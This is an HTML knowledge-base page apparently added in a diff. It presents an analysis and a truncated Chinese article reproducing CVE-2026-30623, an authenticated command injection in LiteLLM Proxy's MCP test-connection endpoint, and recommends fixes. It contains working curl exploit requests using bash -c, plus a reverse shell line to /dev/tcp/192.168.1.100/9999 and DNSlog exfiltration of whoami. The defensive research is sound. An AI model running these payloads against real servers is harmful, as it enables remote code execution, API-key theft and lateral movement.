@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-30623 漏洞分析：LiteLLM Proxy MCP 接口命令注入漏洞复现与源码审计 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-30623 漏洞分析：LiteLLM Proxy MCP 接口命令注入漏洞复现与源码审计</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-11-17
+ · 作者：平安喜乐 · <a href="https://xz.aliyun.com/news/93356" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">漏洞分析</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击、AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+随着大模型应用生态快速发展，MCP（Model Context Protocol）协议正成为 LLM 连接外部工具、本地服务、数据库的标准协议。LiteLLM 作为一款被广泛使用的 LLM 代理网关，支持对接数十种大模型厂商并内置 MCP Server 管理能力，允许注册、测试基于 stdio/http 传输模式的 MCP 服务。stdio 模式本质是网关本地拉起子进程，天然存在命令执行攻击面。CVE-2026-30623 正是 LiteLLM Proxy 中 /mcp-rest/test/connection 接口的命令注入漏洞，属于典型的 AI 大模型网关应用安全漏洞，也是 MCP/AI Agent 工具链安全领域的代表性攻击范式。文章发布于 2026-11-17，完整记录了从 POC 验证到代码溯源的全过程。
+
+【时间线】
+1. 环境准备：Ubuntu 22.04 LTS 靶场部署 LiteLLM Proxy 漏洞版本（Python 3.10+，uvicorn ASGI，监听 127.0.0.1:4000），配置 admin API Key；
+2. 鉴权验证：未携带 API Key 直接请求漏洞接口，返回 401 Authentication Error，确认接口存在前置鉴权，非未授权 RCE；
+3. RCE 触发：携带合法 Bearer Token，构造 stdio 类型 payload（command=bash，args=[&#34;-c&#34;,&#34;...; sleep 3&#34;]），请求耗时约 3.05 秒与 sleep 3 完全匹配，证明命令被服务端执行；
+4. 结果验证：读取 /tmp 落地证明文件，输出 uid/gid/hostname/whoami，文件属主与 LiteLLM Proxy 进程运行用户（sec）一致，RCE 验证成功；
+5. 后续阶段：源码逐行审计定位根因 → 攻击面拓展与边界测试 → 修复方案与安全加固建议输出。
+
+【攻击原理】
+漏洞接口在接收 stdio 类型 MCP Server 配置时，未对传入的 command、args 参数做任何过滤与安全校验，直接将用户可控参数交给子进程执行。完整调用链路：NewMCPServerRequest 数据模型（command/args/env 三字段无任何正则、黑白名单校验）→ add_mcp_server 路由函数（test connection 分支不走数据库写入）→ 参数原样提取（无过滤转义）→ 构造 StdioServerParameters → stdio_client 底层调用 subprocess.Popen([command, *args]) 执行。
+核心原理突破点：subprocess 列表传参 [cmd, arg1, arg2] 只能阻止 shell 元字符注入（如 command=&#34;ls&#34;, args=[&#34;;id&#34;] 不会注入），但攻击者直接控制第一个元素 command，将其设置为 bash 并配合 args=[&#34;-c&#34;,&#34;任意命令&#34;]，bash -c 会把后续字符串作为 shell 脚本解析，从而获得完整 shell 解析能力实现任意命令注入。此外，鉴权仅校验 API Key 是否存在而无细粒度权限控制，测试连接分支独立于数据库持久化分支（/v1/mcp/server），数据库离线不阻断命令执行，进一步降低利用门槛。
+
+【攻击详情】
+- 前置条件：有效 LiteLLM API Key（具备 MCP 服务管理权限），属于权限内命令注入而非未授权漏洞；
+- 复现 payload：transport=stdio，command=bash，args=[&#34;-c&#34;,&#34;id &gt; /tmp/cve-2026-30623_proof.txt 2&gt;&amp;1; hostname &gt;&gt; ...; whoami &gt;&gt; ...; sleep 3&#34;]；
+- 拓展 payload：反弹 shell（bash -i &gt;&amp; /dev/tcp/192.168.1.100/9999 0&gt;&amp;1）、DNSlog 外带盲注（curl http://xxx.dnslog.cn/`whoami`）、时间盲注（sleep）；
+- 绕过思路：不使用 bash，改用 sh、python、perl 等解释器执行代码，或使用 echo 写文件/webshell；
+- 无回显特征：接口只返回 MCP 连接状态不返回命令执行结果，默认为无回显 RCE，需借助写文件、sleep 盲注等手段验证；
+- 权限影响：以 LiteLLM Proxy 服务进程运行用户权限执行，可读取服务器上所有 LLM API Key 与配置文件、窃取环境变量中的模型厂商密钥、植入后门持久化、对内网横向扫描攻击其他服务，若服务以 root 运行则直接服务器接管；
+- 真实业务风险：企业内部部署 LiteLLM 网关向开发/测试人员分发 API Key 并开启 MCP 能力，密钥硬编码在客户端、前端、日志中泄露风险极高，公网部署暴露面更大。
+
+【攻击特征】
+1. AI 生态独特性：利用 MCP stdio 协议原生支持启动本地子进程的设计特性，开发者误将「管理员可信配置入口」开放给携带 API Key 的普通用户，且未限制可执行程序；
+2. 权限内命令注入（需合法鉴权），区别于传统未授权 Web 漏洞；
+3. 无回显 RCE，需盲注验证；
+4. 借助 bash -c 的 shell 解析能力绕过 subprocess 列表传参的注入防护，是 AI 安全审计中最易踩坑的原理误区；
+5. 数据库离线不影响利用（测试连接分支不走数据库写入）；
+6. 攻击范式预示：随着 MCP 协议快速普及，未来大量 LLM 代理、AI Agent 平台接入 stdio 类型 MCP 服务，同类漏洞将持续出现，红队对 LLM 代理/AI Agent 渗透测试时除 prompt 注入、模型泄露外，需重点关注 MCP、工具调用、本地子进程拉起类接口。
+
+【修复与防御】
+- 官方补丁方向：命令白名单机制（将「用户输入命令」改为「用户选择预设服务」，从源头消除攻击面）、禁止 bash/sh/python/perl 等解释器作为 command、API Key 细粒度权限 scope 分离（chat/mcp:read/mcp:write）、子进程沙箱隔离（cgroup/namespaces/seccomp 限制网络出站、文件读写、fork）；
+- 运维临时缓解：禁用 MCP 相关路由、回收非管理员 Key 的 MCP 权限、防火墙限制服务器出站、审计日志监控 /mcp-rest/test/connection 接口中 command 为 bash/sh/python 的请求、升级已修复版本；
+- 开发规范：永远不要将外部用户可控输入直接作为子进程启动命令，stdio 模式优先预注册固定配置，任何拉起子进程的接口必须做最小权限、最小参数校验，并区分「配置持久化接口」与「测试连接接口」的风险差异。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T18:49:06</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">摘要：
+本文针对 LiteLLM Proxy 中 MCP（Model Context Protocol）相关接口存在的命令注入漏洞（CVE-2026-30623）进行完整源码审计、漏洞原理拆解、本地复现、风险评估与修复方案梳理。该漏洞成因是  /mcp-rest/test/connection  接口在接收  stdio  类型 MCP Server 配置时，未对传入的  command 、 args  参数做任何过滤与安全校验，直接将用户可控参数拼接后交给子进程执行，在攻击者持有合法 API Key 的前提下，可实现任意系统命令执行（RCE）。本文从环境搭建、漏洞触发链路、Python 源码逐行审计、Payload 构造、边界场景、防御建议等维度完整复盘，适合红队研究者、SOC 安全工程师、AI 应用安全从业者阅读。
+前言
+随着大模型应用生态快速发展，MCP（Model Context Protocol）协议正在成为 LLM 连接外部工具、本地服务、数据库的标准协议。LiteLLM 作为一款被广泛使用的 LLM 代理网关，支持对接数十种大模型厂商，同时内置了 MCP Server 管理能力，允许用户在网关内注册、测试、管理基于 stdio / http 传输模式的 MCP 服务。
+stdio 模式的 MCP 服务本质是网关本地拉起一个子进程，通过标准输入输出和 MCP 服务通信，这一设计天然存在命令执行的攻击面：如果网关没有严格校验传入的启动命令参数，攻击者就可以控制子进程执行任意系统指令。本次我们审计发现的 CVE-2026-30623 正是这一类典型的 AI 网关应用命令注入漏洞。
+在漏洞复现过程中我们发现：漏洞接口需要携带合法的 Bearer API Key 鉴权，未授权用户无法直接触发；但一旦拿到有效 API Key，即可无限制执行系统命令，直接接管 LiteLLM Proxy 所在服务器。对于企业侧部署的 LiteLLM 代理服务，若 API Key 泄露、权限管控宽松，攻击者可利用该漏洞横向移动、窃取模型密钥、读取服务器敏感配置、植入后门，风险等级为高危。
+本文将按照「环境准备 → 漏洞复现流程 → 源码链路审计 → 漏洞根因分析 → 攻击面拓展与边界测试 → 修复方案与安全加固 → 总结思考」的结构展开，完整记录从 POC 验证到代码溯源的全过程。
+1. 环境准备
+1.1 靶场环境
+操作系统：Ubuntu 22.04 LTS
+靶标程序：LiteLLM Proxy（存在漏洞版本）
+运行时：Python 3.10+，uvicorn ASGI 服务
+数据库：Prisma（PostgreSQL / SQLite，本次复现中数据库报错不影响漏洞触发，对应第一张截图  Database not connected ）
+监听地址： 127.0.0.1:4000
+说明：LiteLLM Proxy 启动时需要数据库存储 MCP Server 配置记录，第一张截图中访问  /v1/mcp/server  返回 500  Database not connected ，是因为数据库未初始化或未连接；但漏洞接口  /mcp-rest/test/connection  并不强依赖数据库写入，鉴权通过后会直接拉起子进程，因此即使数据库报错，RCE 仍然可以成功触发，这是本漏洞一个很有意思的特点。
+1.2 依赖与启动
+部署 LiteLLM Proxy 漏洞版本，安装依赖后启动服务：
+litellm --config config.yaml --port 4000
+配置文件内开启 MCP 功能，同时配置测试用 admin api key： sk-litellm-lab-0001 ，该密钥用于接口鉴权，对应复现 payload 里的  Authorization: Bearer sk-litellm-lab-0001 。
+1.3 工具准备
+curl：用于构造 HTTP 请求，验证接口
+python debugger：源码断点调试，跟踪参数流转
+strace（可选）：跟踪子进程创建，验证 exec 调用
+2. 漏洞复现完整流程
+2.1 第一步：未携带 API Key，接口返回 401 鉴权失败
+首先直接请求漏洞接口，不携带 Authorization 头，验证接口鉴权逻辑。
+curl -i -s -X POST http://127.0.0.1:4000/mcp-rest/test/connection \
+-H &#39;Content-Type: application/json&#39; \
+-d &#39;{&#34;server_id&#34;:&#34;probe&#34;,&#34;server_name&#34;:&#34;probe&#34;,&#34;transport&#34;:&#34;stdio&#34;,&#34;command&#34;:&#34;id&#34;,&#34;args&#34;:[&#34;-c&#34;,&#34;id&#34;]}&#39;
+响应包：
+HTTP/1.1 401 Unauthorized
+{&#34;error&#34;:{&#34;message&#34;:&#34;Authentication Error, No api key passed in.&#34;,&#34;type&#34;:&#34;auth_error&#34;,&#34;param&#34;:&#34;None&#34;,&#34;code&#34;:&#34;401&#34;}}
+这一步验证了接口的前置校验：漏洞接口存在鉴权，无 API Key 无法利用，不是未授权 RCE。这一点在漏洞定级、风险评估中非常关键，很多同类文章容易忽略鉴权前置条件。
+2.2 第二步：携带合法 Bearer Token，构造 RCE Payload
+构造 payload，transport 指定为  stdio ，command 设置为  bash ，args 传入  -c  拼接我们的执行命令，把  id、hostname、whoami  输出写入  /tmp  下的证明文件，增加 sleep 3 秒用于时间盲注判断（也可以替换成反弹 shell、外带 DNS 日志等 payload）。
+PAYLOAD=&#39;{&#34;server_id&#34;:&#34;poc-001&#34;,&#34;server_name&#34;:&#34;poc-001&#34;,&#34;transport&#34;:&#34;stdio&#34;,&#34;command&#34;:&#34;bash&#34;,&#34;args&#34;:[&#34;-c&#34;,&#34;id &gt; /tmp/cve-2026-30623_proof.txt 2&gt;&amp;1; hostname &gt;&gt; /tmp/cve-2026-30623_proof.txt; whoami &gt;&gt; /tmp/cve-2026-30623_proof.txt; sleep 3&#34;]}&#39;
+
+curl -i -s -o logs/s4_resp.txt -w &#39;\n[elapsed] %{time_total}s\n&#39; \
+-X POST http://127.0.0.1:4000/mcp-rest/test/connection \
+-H &#39;Content-Type: application/json&#39; \
+-H &#39;Authorization: Bearer sk-litellm-lab-0001&#39; \
+-d &#34;$PAYLOAD&#34;
+请求执行后，耗时约 3.05s，和 payload 内  sleep 3  完全匹配，证明命令已经被服务端执行。
+2.3 验证
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
